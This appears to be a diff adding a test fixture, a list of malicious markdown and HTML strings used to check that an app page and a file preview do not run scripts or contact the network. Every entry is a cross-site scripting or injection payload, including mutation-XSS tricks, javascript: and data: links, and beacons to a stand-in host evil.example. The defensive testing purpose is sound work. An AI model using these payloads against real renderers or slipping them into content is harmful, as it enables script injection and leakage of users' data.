@@ -1,0 +1,10 @@
+// Markdown that tries to run something or to reach the network. Used on the app's page and on Finder's preview.
+export const RUNS = [
+  '<script>hit()</script>', '<img src=x onerror=hit()>', '<svg onload=hit()>', '<svg><script>hit()</script></svg>', '<iframe src="javascript:hit()"></iframe>', '<iframe srcdoc="<script>hit()</script>"></iframe>',
+  '<a href="javascript:hit()">a</a>', '<a href=" jav&#x09;ascript:hit()">a</a>', '[a](javascript:hit())', '[a](JaVaScRiPt:hit())', '[a](data:text/html,<script>hit()</script>)', '[a](vbscript:x)', '<a href="data:text/html;base64,PHNjcmlwdD4=">a</a>',
+  '<details open ontoggle=hit()><summary>s</summary></details>', '<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=hit()&gt;">', '<form action="https://evil.example"><input name=a><button>go</button></form>', '<object data="x"></object><embed src="x">',
+  '<style>*{background:url(https://evil.example)}</style>', '<link rel=stylesheet href="https://evil.example/x.css">', '<meta http-equiv=refresh content="0;url=https://evil.example">', '<base href="https://evil.example/">', '<video src=x onerror=hit()></video>', '<audio src=x autoplay>',
+  '<noscript><p title="</noscript><img src=x onerror=hit()>">', '<template><img src=x onerror=hit()></template>', '<p style="position:fixed;inset:0;background:url(https://evil.example)">x</p>', '<input autofocus onfocus=hit()>', '<marquee onstart=hit()>x</marquee>',
+  '```mermaid\ngraph TD\nA["<img src=x onerror=hit()>"]\n```', '```"><img src=x onerror=hit()>\nx\n```', '$\\href{javascript:hit()}{x}$', '$$\\htmlData{x=y}{z}\\includegraphics{https://evil.example/a.png}$$', '![x](javascript:hit())', '![x]("onerror="hit())', '<img src="data:text/html,<script>hit()</script>">',
+  '[[x" onclick="hit()|y]]', '---\ntitle: "<img src=x onerror=hit()>"\n---\n<b>x</b>', '| <img src=x onerror=hit()> |\n|---|\n| y |', '- [ ] <img src=x onerror=hit()>', '[^1]\n\n[^1]: <img src=x onerror=hit()>', '> [!NOTE] <img src=x onerror=hit()>\n> x', ':smile" onmouseover="hit():', '*[X]: "><img src=x onerror=hit()>\n\nX',
+];
